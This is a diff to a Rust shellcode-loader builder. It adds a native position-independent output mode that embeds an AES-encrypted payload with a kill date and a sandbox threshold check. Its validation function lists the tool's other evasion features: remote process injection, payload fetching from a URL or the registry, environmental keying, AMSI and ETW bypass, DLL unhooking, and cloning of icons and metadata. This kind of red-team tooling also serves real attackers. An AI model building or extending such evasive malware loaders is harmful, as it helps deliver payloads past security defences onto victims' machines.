@@ -59,6 +59,42 @@ pub fn build(config: &BuildConfig) -> anyhow::Result<BuildResult> {
     // 2. Encrypt
     let encrypted = encrypt::encrypt_aes256_cbc(&payload_bytes);
 
+    // PIC is a separate freestanding backend. The regular generated Rust
+    // loader is a PE with imports, relocations, TLS, and runtime state; its
+    // .text section cannot be used as shellcode.
+    if config.output_format == OutputFormat::Pic {
+        validate_pic_config(config)?;
+        let kill_date = config.kill_date.clone().unwrap_or_else(|| {
+            chrono::Utc::now()
+                .checked_add_signed(chrono::Duration::days(30))
+                .unwrap_or_else(chrono::Utc::now)
+                .format("%Y-%m-%d")
+                .to_string()
+        });
+        let kill_date_unix = chrono::NaiveDate::parse_from_str(&kill_date, "%Y-%m-%d")
+            .map_err(|e| anyhow::anyhow!("invalid PIC kill date {kill_date:?}: {e}"))?
+            .and_hms_opt(23, 59, 59)
+            .ok_or_else(|| anyhow::anyhow!("invalid PIC kill date {kill_date:?}"))?
+            .and_utc()
+            .timestamp() as u64;
+        let result = crate::output::pic::build(
+            &crate::output::pic::PicBuildConfig {
+                ciphertext: &encrypted.ciphertext,
+                key: &encrypted.key,
+                iv: &encrypted.iv,
+                payload_len: payload_bytes.len(),
+                kill_date_unix,
+                threshold_checks: config.sandbox.as_deref() == Some("Threshold"),
+            },
+            &config.output_file,
+        )?;
+        return Ok(BuildResult {
+            output_path: config.output_file.clone(),
+            loader_source: result.source,
+            temp_dir: result.temp_dir,
+        });
+    }
+
     // 3. Encode
     let encoded = encode::encode_payload(&encrypted.ciphertext, config.encoding);
 
@@ -207,6 +243,34 @@ pub fn build(config: &BuildConfig) -> anyhow::Result<BuildResult> {
         loader_source,
         temp_dir,
     })
+}
+
+fn validate_pic_config(config: &BuildConfig) -> anyhow::Result<()> {
+    if config.input_format != InputFormat::Shellcode {
+        anyhow::bail!("native PIC output currently supports raw shellcode input only");
+    }
+    if !matches!(config.injection_method, InjectionMethod::LocalCrt) {
+        anyhow::bail!("native PIC output executes locally; remote injection belongs to the consuming loader");
+    }
+    if config.shellcode_file.is_some() || config.reg_payload.is_some() || config.shellcode_url.is_some() {
+        anyhow::bail!("native PIC output currently requires an embedded payload");
+    }
+    if !matches!(config.encoding, EncodingType::IntArray) {
+        anyhow::bail!("native PIC output currently supports the default encoding only");
+    }
+    if !matches!(config.sandbox.as_deref(), None | Some("Threshold")) {
+        anyhow::bail!("native PIC output currently supports only --sandbox Threshold");
+    }
+    if config.env_domain.is_some() || config.env_host.is_some() {
+        anyhow::bail!("native PIC output does not yet support environmental domain or hostname keying");
+    }
+    if config.amsi_bypass || config.etw_bypass || config.unhook_dll.is_some() || config.interactive_ps {
+        anyhow::bail!("native PIC output does not support PE/.NET bypass or interactive PowerShell options");
+    }
+    if config.icon_path.is_some() || config.clone_metadata_path.is_some() {
+        anyhow::bail!("native PIC output cannot contain PE icons or version metadata");
+    }
+    Ok(())
 }
 
 fn compile_loader(
